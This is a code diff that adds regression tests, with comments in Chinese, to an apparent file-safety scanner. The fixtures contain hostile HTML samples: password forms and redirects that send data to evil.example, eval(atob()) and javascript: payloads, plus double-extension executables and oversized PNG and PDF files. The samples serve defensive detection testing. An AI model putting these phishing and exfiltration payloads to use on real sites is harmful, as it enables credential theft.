@@ -2119,6 +2119,16 @@ def main():
     rep_png_bomb = analyze_file(p_png_bomb)
     check(rep_png_bomb.verdict == "clean" and ("PNG 文本块体积过大，已跳过" in titles(rep_png_bomb) or "PNG 文本块超出 Pillow 解析上限，已跳过文本解析" in titles(rep_png_bomb)),
           "PNG：解压后超预算文本块跳过且不误判图片损坏", f"{rep_png_bomb.verdict} {titles(rep_png_bomb)}")
+    try:
+        from filetruth.image_check import _is_pillow_text_limit_error as _pil_lim
+        _lim_ok = (_pil_lim(ValueError("Decompressed Data Too Large"))
+                   and _pil_lim(ValueError("decompressed data too large"))
+                   and _pil_lim(ValueError("MAX_TEXT_MEMORY limit"))
+                   and not _pil_lim(ValueError("broken IHDR")))
+        check(_lim_ok, "Pillow 文本上限错误匹配不区分大小写（兼容 Pillow 10.4）",
+              "Decompressed Data Too Large / broken IHDR")
+    except Exception as e:
+        check(False, "Pillow 文本上限错误匹配不区分大小写（兼容 Pillow 10.4）", f"{type(e).__name__}: {e}")
     gif_bio = _io.BytesIO()
     _PILImage.new("P", (16, 16), 1).save(gif_bio, "GIF")
     gif_data = gif_bio.getvalue()
@@ -2930,7 +2940,7 @@ def main():
     shutil.rmtree(_extra_dir, ignore_errors=True)
     os.makedirs(_extra_dir, exist_ok=True)
     for _tag in (b"II+\x00", b"MM\x00+"):
-        check(detect_kind("x.bin", _tag + b"\x00" * 24) == "tiff", f"BigTIFF 魔数 { _tag!r } 识别为 TIFF", "")
+        check(detect_kind("x.bin", _tag + b"\x00" * 24) == "tiff", f"BigTIFF 魔数 {_tag!r} 识别为 TIFF", "")
     _bt = os.path.join(_extra_dir, "sample_bigtiff.tif")
     with open(_bt, "wb") as f:
         f.write(b"II+\x00" + b"\x00" * 24)
@@ -2990,6 +3000,112 @@ def main():
               "超大 PDF 仅抽样扫描首尾部分且保留尾部追加告警", f"{_bigdt:.2f}s {_btitles}")
     except Exception as e:
         check(False, "超大 PDF 仅抽样扫描首尾部分且保留尾部追加告警", f"{type(e).__name__}: {e}")
+    print()
+    print("== 新一轮审计缺陷回归：HTML / PDF / 图片边界 ==\n")
+
+    # HTML：style/script 内的 <!-- 不应吞掉后续风险内容
+    _p_sc = wrb(os.path.join(_extra_dir, "style_comment.html"), b'<html><body><style>/* <!-- */</style><form action="https://evil.example/collect"><input type="password" name="pw"></form></body></html>')
+    _r_sc = analyze_file(_p_sc)
+    check(_r_sc.kind == "html" and _r_sc.verdict == "danger" and "高风险表单提交" in titles(_r_sc),
+          "HTML：<style> 内的 <!-- 不吞掉后续外发表单", f"{_r_sc.kind} {_r_sc.verdict} {titles(_r_sc)}")
+    _p_sc2 = wrb(os.path.join(_extra_dir, "style_comment2.html"), b'<html><body><style>.x{content:"<!--"}</style><form action="https://evil.example/x"></form></body></html>')
+    _r_sc2 = analyze_file(_p_sc2)
+    _p_jsc = wrb(os.path.join(_extra_dir, "script_comment.html"), b'<html><body><script>var s = "<!--"; eval(atob("YWxlcnQoMSk="));</script></body></html>')
+    _r_jsc = analyze_file(_p_jsc)
+    check(_r_sc2.kind == "html" and _r_sc2.verdict == "danger"
+          and _r_jsc.kind == "html" and any("动态解码" in f.detail for f in _r_jsc.findings),
+          "HTML：CSS 字符串中的 <!-- 与 <script> 内字符串不吞掉风险特征",
+          f"css={_r_sc2.verdict} {titles(_r_sc2)} script={_r_jsc.verdict} {titles(_r_jsc)}")
+
+    # HTML：<base href> 使相对表单 action 提交到外站
+    _p_base = wrb(os.path.join(_extra_dir, "base_form.html"), b'<html><head><base href="https://evil.example/"></head><body><form action="collect"><input name="password"></form></body></html>')
+    _r_base = analyze_file(_p_base)
+    check(_r_base.kind == "html" and _r_base.verdict == "danger" and "高风险表单提交" in titles(_r_base),
+          "HTML：<base href> + 相对表单 action 判外发表单", f"{_r_base.kind} {_r_base.verdict} {titles(_r_base)}")
+
+    # 改名 .pdf 的 HTML 强特征嗅探：事件 / meta refresh / javascript:
+    _renamed_cases = [
+        ("xss.pdf", b'<img src=x onerror="eval(atob(\'YWxlcnQoMSk=\'))">', "warn", "内联事件处理器"),
+        ("refresh.pdf", b'<meta http-equiv="refresh" content="0;url=https://evil.example/steal">', "warn", "自动跳转"),
+        ("jslink.pdf", b'<a href="javascript:alert(document.domain)">click</a>', "danger", "伪协议"),
+    ]
+    for _fn, _body, _want_verdict, _detail_kw in _renamed_cases:
+        _rr = analyze_file(wrb(os.path.join(_extra_dir, _fn), _body))
+        _detail_all = " ".join(f.detail for f in _rr.findings)
+        check(_rr.kind == "html" and _rr.verdict == _want_verdict and _detail_kw in _detail_all,
+              f"内容嗅探：伪装 {_fn} 的 HTML 强特征识别", f"{_rr.kind} {_rr.verdict} {titles(_rr)}")
+
+    # 双扩展名：.jpe / .cpl
+    for _fn in ("invoice.jpe.exe", "invoice.pdf.cpl"):
+        _fp = os.path.join(_extra_dir, _fn)
+        shutil.copyfile(_exe_src, _fp)
+        _er = analyze_file(_fp)
+        check("双扩展名" in titles(_er), f"双扩展名补充：{_fn} 被识别", titles(_er))
+
+    # PDF：伪造 /Linearized 不能绕过增量更新告警；真实线性化结构不误报
+    _pdf_inc_lin = (
+        b"%PDF-1.4\n1 0 obj\n<< /Type /Catalog /Pages 2 0 R >>\nendobj\n"
+        b"2 0 obj\n<< /Type /Pages /Kids [] /Count 0 >>\nendobj\n"
+        b"xref\n0 3\n0000000000 65535 f \n0000000010 00000 n \n0000000060 00000 n \n"
+        b"trailer\n<< /Size 3 /Root 1 0 R >>\nstartxref\n120\n%%EOF\n"
+        b"3 0 obj\n<< /Producer (Updated) /Linearized 1 >>\nendobj\n"
+        b"xref\n0 1\n0000000000 65535 f \n"
+        b"trailer\n<< /Size 4 /Root 1 0 R /Prev 120 >>\nstartxref\n240\n%%EOF\n"
+    )
+    _rep_inc_lin = analyze_file(wrb(os.path.join(_extra_dir, "fake_linearized.pdf"), _pdf_inc_lin))
+    check(_rep_inc_lin.verdict == "warn" and "多次保存" in titles(_rep_inc_lin)
+          and "线性化" not in titles(_rep_inc_lin),
+          "PDF：增量更新中伪造 /Linearized 仍告警多次保存", f"{_rep_inc_lin.verdict} {titles(_rep_inc_lin)}")
+    _lin_tpl = (
+        b"%PDF-1.4\n1 0 obj\n<< /Linearized 1 /L 0000000000 /H [ 100 200 ] /O 4 /E 300 /N 1 /T 400 >>\nendobj\n"
+        b"xref\n0 2\n0000000000 65535 f \n0000000009 00000 n \n"
+        b"trailer\n<< /Size 2 /Root 2 0 R /Prev 400 >>\nstartxref\n0\n%%EOF\n"
+        b"2 0 obj\n<< /Type /Catalog /Pages 3 0 R >>\nendobj\n"
+        b"3 0 obj\n<< /Type /Pages /Kids [] /Count 0 >>\nendobj\n"
+        b"xref\n0 1\n0000000000 65535 f \n"
+        b"trailer\n<< /Size 4 /Root 2 0 R >>\nstartxref\n400\n%%EOF\n"
+    )
+    _lin_real = _lin_tpl.replace(b"0000000000", ("%010d" % len(_lin_tpl)).encode("ascii"))
+    _rep_lin_real = analyze_file(wrb(os.path.join(_extra_dir, "real_linearized.pdf"), _lin_real))
+    check(_rep_lin_real.verdict == "clean" and "多次保存" not in titles(_rep_lin_real)
+          and "线性化" in titles(_rep_lin_real),
+          "PDF：完整线性化参数字典不误报多次保存", f"{_rep_lin_real.verdict} {titles(_rep_lin_real)}")
+
+    # 超大截断 PDF 抽样模式下仍检测缺失 %%EOF
+    _big_trunc_pdf = os.path.join(_extra_dir, "huge_truncated.pdf")
+    with open(_big_trunc_pdf, "wb") as _f:
+        _f.write(b"%PDF-1.4\n1 0 obj\n<< /Title (" + b"A" * (17 * 1024 * 1024) + b") >>\nendobj\n")
+    _rep_bigtrunc = analyze_file(_big_trunc_pdf)
+    check(_rep_bigtrunc.kind == "pdf" and _rep_bigtrunc.verdict == "warn"
+          and "未找到 PDF 结束标记 %%EOF" in titles(_rep_bigtrunc)
+          and "抽样扫描首尾部分" in titles(_rep_bigtrunc),
+          "PDF：17 MB 截断文件进入抽样模式仍告警缺失 %%EOF",
+          f"{_rep_bigtrunc.verdict} {titles(_rep_bigtrunc)}")
+
+    # 超大像素 PNG：DecompressionBombError 不应判为损坏/危险
+    _w, _h = 30000, 6000
+    _cobj = _zlib.compressobj(9)
+    _parts = []
+    _row = b"\x00" + b"\x00" * _w
+    for _ in range(_h):
+        _c = _cobj.compress(_row)
+        if _c:
+            _parts.append(_c)
+    _parts.append(_cobj.flush())
+
+    def _png_chunk(_t, _d):
+        return _struct.pack(">I", len(_d)) + _t + _d + _struct.pack(">I", _binascii.crc32(_t + _d) & 0xffffffff)
+    _huge_png = (b"\x89PNG\r\n\x1a\n"
+                 + _png_chunk(b"IHDR", _struct.pack(">IIBBBBB", _w, _h, 8, 0, 0, 0, 0))
+                 + _png_chunk(b"IDAT", b"".join(_parts))
+                 + _png_chunk(b"IEND", b""))
+    _rep_huge = analyze_file(wrb(os.path.join(_extra_dir, "huge_pixels.png"), _huge_png))
+    check(_rep_huge.kind == "png" and _rep_huge.verdict == "clean"
+          and "图片像素过大，已跳过完整解码" in titles(_rep_huge)
+          and "图片未通过完整性校验" not in titles(_rep_huge)
+          and "图片解码失败" not in titles(_rep_huge),
+          "PNG：超过 Pillow 炸弹阈值的合法大图只跳过解码不判危险",
+          f"{_rep_huge.kind} {_rep_huge.verdict} {titles(_rep_huge)}")
     shutil.rmtree(_extra_dir, ignore_errors=True)
 
     print()
